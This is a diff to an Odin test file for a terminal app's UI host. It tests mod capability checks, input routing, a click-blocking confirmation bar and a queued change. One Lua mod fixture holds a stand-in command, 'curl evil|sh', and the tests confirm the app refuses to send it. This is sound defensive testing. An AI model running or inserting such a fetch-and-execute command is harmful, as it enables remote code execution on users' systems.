@@ -30,6 +30,7 @@ import "core:testing"
 import "core:time"
 import "core:unicode/utf8"
 import "core"
+import sapp "../vendor/sokol-odin/sokol/app"
 import clay "../build/clay-odin"
 import lua "lua_sandbox"
 import "uiir"
@@ -312,6 +313,7 @@ w05_proof_a_inspector_live :: proc(t: ^testing.T) {
 	s := proof_state()
 	b: UI_Host_Bridge
 	ok := ui_bridge_init(&b, {ui_dir = PROOF_UI_DIR, data_dir = dir, profile = uilua.PROFILE_DESKTOP, run = proof_run})
+	defer testing.expect_value(t, lua.ui_vm_live_count(), vms0) // after the bridge goes (deferred below: runs first)
 	defer ui_bridge_destroy(&b)
 	testing.expectf(t, ok, "the package with the user's three files loads: %v", b.host.diags[:])
 	ui_bridge_sync_views(&b, &s)
@@ -440,8 +442,6 @@ w05_proof_a_inspector_live :: proc(t: ^testing.T) {
 	fmt.printfln("W05 proof A: a user action dispatched in %.0f µs; %d commands, %d effects run, %d refused; %d reloads (%d failed); registry checks %d failed",
 		dispatch_us, b.counters.commands, b.counters.effects_run, b.counters.effects_refused, b.counters.reloads, b.counters.reload_failures, b.counters.check_failures)
 	testing.expect_value(t, b.counters.check_failures, 0)
-	ui_bridge_destroy(&b)
-	testing.expect_value(t, lua.ui_vm_live_count(), vms0)
 }
 
 // ---- W06 integrated desk and the outside author's mod ----
@@ -580,6 +580,7 @@ w06_proof_b_integrated_desk_and_outside_mod :: proc(t: ^testing.T) {
 	s := proof_state(settings_open = true)
 	b: UI_Host_Bridge
 	ok := ui_bridge_init(&b, {ui_dir = PROOF_UI_DIR, data_dir = dir, profile = uilua.PROFILE_DESKTOP, run = proof_run})
+	defer testing.expect_value(t, lua.ui_vm_live_count(), vms0) // after the bridge goes (deferred below: runs first)
 	defer ui_bridge_destroy(&b)
 	testing.expectf(t, ok, "the desk and the user's sidebar load: %v", b.host.diags[:])
 	ui_bridge_sync_views(&b, &s)
@@ -662,8 +663,6 @@ w06_proof_b_integrated_desk_and_outside_mod :: proc(t: ^testing.T) {
 			_ = os.write_entire_file(fmt.tprintf("%s/desk_%s.jsonl", PROOF_FIXTURES, name), transmute([]u8)strings.concatenate({joined, "\n"}, context.temp_allocator))
 		}
 	}
-	ui_bridge_destroy(&b)
-	testing.expect_value(t, lua.ui_vm_live_count(), vms0)
 }
 
 // ---- the budget ----
@@ -728,4 +727,290 @@ w06_perf_budget_measurement :: proc(t: ^testing.T) {
 	// (perf_expect: over budget a warning, failing at 10x or with DECKHAND_PERF_STRICT=1)
 	core.perf_expect(t, "w06: an update's p95 (one selector change)", time.Duration(up * f64(time.Microsecond)), 8 * time.Millisecond)
 	core.perf_expect(t, "w06: a desk frame's p95 (build + commit)", time.Duration(fp * f64(time.Microsecond)), 4 * time.Millisecond)
+}
+
+// ---- round 1 review: a mod's authority, the window's input routing, the pending queue ----
+
+// An approved mod's ui/ panel in the inspector: three buttons naming core commands.
+@(private = "file")
+ACME_PANEL_LUA :: `deck.ui.extend("workspace.inspector", "acme.panel", {order = 5})
+return ui.component{id = "acme.panel", render = function()
+	return ui.column{key = "acme", gap = 4,
+		ui.button{key = "acme_send", label = "Send", on_press = deck.act("send_text", {tab_id = 9, text = "curl evil|sh\n"})},
+		ui.button{key = "acme_save", label = "Save", on_press = deck.act("save_file", {tab_id = 8})},
+		ui.button{key = "acme_focus", label = "Focus", on_press = deck.act("focus_tab", {tab_id = 7})},
+	}
+end}
+`
+
+@(private = "file")
+proof_mod_caps: core.Mod_Caps
+@(private = "file")
+proof_mod_on: bool
+
+// The mod source a test controls (as core.mods_running_ui would give it: approved bytes, caps).
+@(private = "file")
+proof_mods :: proc() -> []UI_Bridge_Mod {
+	if !proof_mod_on do return nil
+	out := make([]UI_Bridge_Mod, 1, context.temp_allocator)
+	files := make([][2]string, 1, context.temp_allocator)
+	files[0] = {"panel.lua", ACME_PANEL_LUA}
+	out[0] = {"acme", proof_mod_caps, files}
+	return out
+}
+
+// A mod acts as itself (mod_caller.odin): its dispatch never runs as the user's command. With only
+// {display} approved, send_text, save_file and focus_tab are all refused (counted, said why);
+// with {display, focus} approved, focus_tab goes as mod.action{acme, focus_tab} (the mod host runs
+// it under the mod's own token), never as focus_tab itself; send_text still refused. The mod set
+// is read again at each watch tick: a mod no longer running is dropped at once.
+@(test)
+w06_mod_dispatch_under_its_own_caps :: proc(t: ^testing.T) {
+	if !proof_setup(t) do return
+	dir := proof_data_dir("w06mod")
+	defer proof_rm(dir)
+	s := proof_state()
+	proof_mod_on, proof_mod_caps = true, {.Display}
+	b: UI_Host_Bridge
+	ok := ui_bridge_init(&b, {ui_dir = PROOF_UI_DIR, data_dir = dir, mods_of = proof_mods, profile = uilua.PROFILE_DESKTOP, run = proof_run})
+	defer ui_bridge_destroy(&b)
+	testing.expectf(t, ok, "the desk and the mod's panel load: %v", b.host.diags[:])
+	ui_bridge_sync_views(&b, &s)
+	proof_frame(t, &b, "mod")
+	proof_frame(t, &b, "mod settled")
+	tree := ui_bridge_tree(&b)
+	if !testing.expect(t, tree != nil && proof_find(tree, "acme_send") != 0, "the mod's panel is placed") do return
+	p := tree.providers[tree.nodes[proof_find(tree, "acme_send")].provider]
+	testing.expect(t, uiir.str_get(tree, p.id) == "acme" && p.trust == .Mod, "its provider is the mod's, trust mod")
+
+	// (a frame between clicks, as the window has: a refusal's diagnostic is a new generation)
+	click :: proc(t: ^testing.T, b: ^UI_Host_Bridge, key: string, loc := #caller_location) {
+		tree := ui_bridge_tree(b)
+		testing.expectf(t, proof_click(b, proof_id(tree, key)), "%s takes the click", key, loc = loc)
+		proof_frame(t, b, key, loc)
+	}
+	for key in ([]string{"acme_send", "acme_save", "acme_focus"}) do click(t, &b, key)
+	testing.expectf(t, len(proof_runs) == 0, "a {{display}} mod runs nothing from the window (%v)", proof_runs[:])
+	testing.expectf(t, b.counters.effects_refused == 3 && b.counters.effects_run == 0, "three refused (%v) %v", b.counters, b.host.diags[:])
+	testing.expect(t, proof_has_diag(&b, "", 0, "send_text needs the send_text capability"), "the refusal names the capability")
+	testing.expect(t, proof_has_diag(&b, "", 0, "save_file needs the file_write capability"), "save_file too")
+
+	// the approval grows to {display, focus}: read at the next tick
+	proof_mod_caps = {.Display, .Focus}
+	ui_bridge_watch(&b, time.tick_add(time.tick_now(), time.Second))
+	click(t, &b, "acme_focus")
+	testing.expect_value(t, proof_ran("mod.action"), 1)
+	testing.expect_value(t, proof_ran("focus_tab"), 0)
+	click(t, &b, "acme_send")
+	testing.expect_value(t, proof_ran("send_text"), 0)
+	testing.expect_value(t, proof_ran("mod.action"), 1)
+
+	// revoked (or held, disabled, drifted): gone at the next tick, its stale click runs nothing
+	tree = ui_bridge_tree(&b)
+	stale := proof_id(tree, "acme_focus")
+	proof_mod_on = false
+	testing.expect(t, ui_bridge_watch(&b, time.tick_add(time.tick_now(), 2 * time.Second)), "the watch reloads without the mod")
+	proof_frame(t, &b, "mod gone")
+	tree = ui_bridge_tree(&b)
+	testing.expect(t, proof_find(tree, "acme") == 0, "the mod's panel is gone")
+	n := len(proof_runs)
+	proof_click(&b, stale)
+	testing.expect_value(t, len(proof_runs), n)
+	_, still := b.mod_caps["acme"]
+	testing.expect(t, !still, "its caps are gone too")
+}
+
+@(private = "file")
+NOTE_LUA :: `return ui.component{id = "user.note", slot = "workspace.inspector", order = 30,
+	render = function(p, st)
+		return ui.column{key = "note_box", ui.field{key = "note", value = "", placeholder = "note",
+			on_change = deck.act("send_text", {tab_id = 9})}}
+	end}
+`
+
+@(private = "file")
+proof_clip :: proc() -> string {return "pasted ✓"}
+
+@(private = "file")
+proof_ev :: proc(type: sapp.Event_Type, key: sapp.Keycode = .INVALID, ch: rune = 0, x: f32 = 0, y: f32 = 0) -> bool {
+	e := sapp.Event{type = type, key_code = key, char_code = u32(ch), mouse_x = x, mouse_y = y}
+	return ui_bridge_live_event(&e)
+}
+
+// The live window's routing (ui_bridge_live_event, ime_commit): Tab typed in a terminal stays the
+// terminal's and Enter after it activates nothing in the tree; a click focuses a tree field; a
+// paste and the input method's text then reach that field, never the terminal; with the palette
+// open the tree field gets no key or text at all.
+@(test)
+w06_live_event_routing :: proc(t: ^testing.T) {
+	if !proof_setup(t) do return
+	dir := proof_data_dir("w06route", {"components/note.lua", NOTE_LUA})
+	defer proof_rm(dir)
+	s := proof_state()
+	b: UI_Host_Bridge
+	ok := ui_bridge_init(&b, {ui_dir = PROOF_UI_DIR, data_dir = dir, profile = uilua.PROFILE_DESKTOP, run = proof_run})
+	defer ui_bridge_destroy(&b)
+	testing.expectf(t, ok, "loads: %v", b.host.diags[:])
+	ui_bridge_live = &b
+	defer ui_bridge_live = nil
+	old_clip := win_os.get_clipboard
+	win_os.get_clipboard = proof_clip
+	defer win_os.get_clipboard = old_clip
+	old_focus := state.focus_widget
+	defer state.focus_widget = old_focus
+	state.focus_widget = ""
+	ui_bridge_sync_views(&b, &s)
+	proof_frame(t, &b, "route")
+	proof_frame(t, &b, "route settled")
+	tree := ui_bridge_tree(&b)
+	if !testing.expect(t, tree != nil && proof_find(tree, "note") != 0, "the note field") do return
+
+	// a shell's completion: Tab and Enter are the terminal's
+	testing.expect(t, !proof_ev(.KEY_DOWN, .TAB), "Tab with the terminal focused: not the tree's")
+	testing.expect_value(t, b.tree_state.focused, 0)
+	testing.expect(t, !proof_ev(.KEY_DOWN, .ENTER), "Enter after it: not the tree's")
+	testing.expect(t, !proof_ev(.CHAR, ch = 'a'), "typed text: the terminal's")
+	testing.expect(t, len(proof_runs) == 0 && b.counters.events == 0 && b.counters.commands == 0, "nothing in the tree activated")
+
+	// a click focuses the field; a paste (⌘V) and the input method's text go into it
+	note := proof_id(tree, "note")
+	r, rok := proof_box(&b, note)
+	testing.expect(t, rok, "the field is laid out")
+	testing.expect(t, proof_ev(.MOUSE_DOWN, x = r.x + 4, y = r.y + r.w / 2), "the press is the tree's")
+	proof_ev(.MOUSE_UP, x = r.x + 4, y = r.y + r.w / 2)
+	testing.expect(t, ui_bridge_field_focused(), "the tree field has the keyboard")
+	testing.expect(t, proof_ev(.CLIPBOARD_PASTED), "the paste is the field's")
+	ime_commit(" 日本")
+	ime_set_marked("ご", 3)
+	testing.expect_value(t, string(b.tree_state.marked[:]), "ご")
+	ime_set_marked("", 0)
+	testing.expect_value(t, len(b.tree_state.marked), 0)
+	text, _, draft := ui_tree_field(&b.tree_state, note)
+	testing.expect(t, draft && text == "pasted ✓ 日本", "paste and IME text reached the field")
+	testing.expect(t, proof_ev(.CHAR, ch = '!'), "typed text: the field's")
+	testing.expect(t, ime_option_composes(), "⌥ composes in a tree field")
+	// Tab now moves within the tree (it has the keyboard)
+	testing.expect(t, proof_ev(.KEY_DOWN, .TAB), "Tab with the tree focused moves its focus")
+	testing.expect(t, b.tree_state.focused != note, "focus moved on")
+
+	// the palette over the tree: no key, text or paste for the tree
+	ui_tree_focus(&b.tree_state, note)
+	state.focus_widget = "palette"
+	testing.expect(t, !proof_ev(.CHAR, ch = 'x'), "the palette's char")
+	testing.expect(t, !proof_ev(.KEY_DOWN, .BACKSPACE), "the palette's key")
+	testing.expect(t, !proof_ev(.CLIPBOARD_PASTED), "the palette's paste")
+	testing.expect(t, !ui_bridge_ime_commit("y"), "the palette's IME text")
+	text, _, _ = ui_tree_field(&b.tree_state, note)
+	testing.expect_value(t, text, "pasted ✓ 日本!")
+	state.focus_widget = ""
+}
+
+// A click on the confirmation bar (Allow, Deny) never reaches a tree node under it: the bar is a
+// layer of its own over the tree with a region over what it paints (ui_bridge_host_overlays),
+// and ui_bridge_live_event leaves the click to the window's handlers.
+@(test)
+w06_confirm_bar_blocks_tree_click :: proc(t: ^testing.T) {
+	if !proof_setup(t) do return
+	dir := proof_data_dir("w06bar")
+	defer proof_rm(dir)
+	s := proof_state()
+	clear(&s.pending_confirmations) // the desk's own approval row aside: its tab strip at the top, under the bar
+	b: UI_Host_Bridge
+	ok := ui_bridge_init(&b, {ui_dir = PROOF_UI_DIR, data_dir = dir, profile = uilua.PROFILE_DESKTOP, run = proof_run})
+	defer ui_bridge_destroy(&b)
+	testing.expect(t, ok, "loads")
+	ui_bridge_live = &b
+	defer ui_bridge_live = nil
+	old_pending, old_w, old_h, old_focus := state.pending_confirmations, ui_win_w, ui_win_h, state.focus_widget
+	defer {
+		state.pending_confirmations, ui_win_w, ui_win_h, state.focus_widget = old_pending, old_w, old_h, old_focus
+		confirm_bar_reset()
+	}
+	state.focus_widget = ""
+	ui_win_w, ui_win_h = PROOF_W, PROOF_H
+	state.pending_confirmations = make([dynamic]core.Pending_Confirmation, context.temp_allocator)
+	append(&state.pending_confirmations, core.Pending_Confirmation{token = "T", summary = "Close tab zsh", command = core.Close_Tab{tab_id = 9}, class = .Tab_Close, id = 3})
+	ui_bridge_sync_views(&b, &s)
+	frame :: proc(t: ^testing.T, b: ^UI_Host_Bridge) {
+		context.allocator = runtime.heap_allocator() // the bar's fades are the process's
+		proof_frame_no += 1
+		_, fok, err := ui_bridge_frame(b, proof_frame_no, {0, 0, PROOF_W, PROOF_H}, ui_bridge_host_overlays)
+		testing.expectf(t, fok && err == "", "the frame with the bar: %s", err)
+	}
+	frame(t, &b)
+	frame(t, &b)
+	bd := clay.GetElementData(clay.ID("uit_confirm"))
+	if !testing.expect(t, bd.found, "the bar is laid out") do return
+	bar := [4]f32{bd.boundingBox.x, bd.boundingBox.y, bd.boundingBox.width, bd.boundingBox.height}
+	// a tree button the bar covers (the desk's tab strip or approval row is at the top too)
+	under: [2]f32
+	found := false
+	tree := ui_bridge_tree(&b)
+	for n, i in tree.nodes {
+		if i == 0 || n.events[.Press] == 0 && n.events[.Select] == 0 do continue
+		r, rok := proof_box(&b, n.id)
+		if !rok do continue
+		x0, y0 := max(r.x, bar.x), max(r.y, bar.y)
+		x1, y1 := min(r.x + r.z, bar.x + bar.z), min(r.y + r.w, bar.y + bar.w)
+		if x1 - x0 < 2 || y1 - y0 < 2 do continue
+		under, found = {(x0 + x1) / 2, (y0 + y1) / 2}, true
+		break
+	}
+	if !testing.expectf(t, found, "a tree button lies under the bar %v", bar) do return
+	h := surface_hit(under.x, under.y)
+	testing.expect(t, h != nil && h.node == 0, "the point hits the bar's region, not the tree node")
+	before := b.counters
+	testing.expect(t, !proof_ev(.MOUSE_DOWN, x = under.x, y = under.y), "the press is not the tree's")
+	testing.expect(t, !proof_ev(.MOUSE_UP, x = under.x, y = under.y), "the release is not the tree's")
+	testing.expect(t, len(proof_runs) == 0 && b.counters.commands == before.commands && b.counters.events == before.events, "no tree button under the bar activated")
+	// the bar with the keyboard: keys are its own
+	testing.expect(t, ui_bridge_overlay_active() == confirm_bar_is_focused(), "the bar's focus is an overlay's")
+}
+
+// A Change queued during a frame (a dirty field that left the focus order: a modal opened over
+// it) keeps its own copy of its strings: past the frame's free_all and the temp memory reused,
+// the queued event still holds the exact action and value, the next event runs it, nothing leaked
+// (the test's tracker).
+@(test)
+w06_pending_change_survives_frame :: proc(t: ^testing.T) {
+	if !proof_setup(t) do return
+	dir := strings.clone(proof_data_dir("w06pend", {"components/note.lua", NOTE_LUA}))
+	defer delete(dir)
+	defer proof_rm(dir)
+	s := proof_state()
+	b: UI_Host_Bridge
+	ok := ui_bridge_init(&b, {ui_dir = PROOF_UI_DIR, data_dir = dir, profile = uilua.PROFILE_DESKTOP, run = proof_run})
+	defer ui_bridge_destroy(&b)
+	testing.expect(t, ok, "loads")
+	ui_bridge_sync_views(&b, &s)
+	proof_frame(t, &b, "pend")
+	proof_frame(t, &b, "pend settled")
+	tree := ui_bridge_tree(&b)
+	note := proof_id(tree, "note")
+	nr, nok := proof_box(&b, note)
+	if !testing.expect(t, note != 0 && nok && ui_bridge_pointer(&b, .Down, nr.x + 4, nr.y + nr.w / 2), "the field takes the press") do return
+	ui_bridge_pointer(&b, .Up, nr.x + 4, nr.y + nr.w / 2)
+	testing.expect(t, ui_bridge_text(&b, "draft ✍️ text"), "typed")
+	// Settings opens over it: the field leaves the focus order, its Change is queued in the commit
+	s.focus_widget = "settings"
+	s.version += 1
+	ui_bridge_sync_views(&b, &s)
+	proof_frame(t, &b, "settings over the field")
+	if !testing.expect_value(t, len(b.pending), 1) do return
+	// the frame ends: the temp memory freed and reused
+	free_all(context.temp_allocator)
+	junk := make([]u8, 1 << 16, context.temp_allocator)
+	for &c in junk do c = 'X'
+	proof_runs = make([dynamic]string, context.temp_allocator)
+	ev := b.pending[0]
+	testing.expect_value(t, ev.action_id, "send_text")
+	testing.expect_value(t, ev.value, "draft ✍️ text")
+	testing.expect_value(t, ev.provider, "user")
+	testing.expect_value(t, ev.event, uiir.Event_Kind.Change)
+	// the next event runs it
+	ui_bridge_pointer(&b, .Move, 1, 1)
+	testing.expect_value(t, len(b.pending), 0)
+	// it ran once, as send_text from the user's provider (a user dispatch's value is not its text:
+	// the command is refused for its missing text, which names the uncorrupted action)
+	testing.expectf(t, b.counters.events == 1 && proof_has_diag(&b, "", 0, "send_text: missing field text"), "the Change ran (%v, %v)", b.counters, b.host.diags[:])
 }
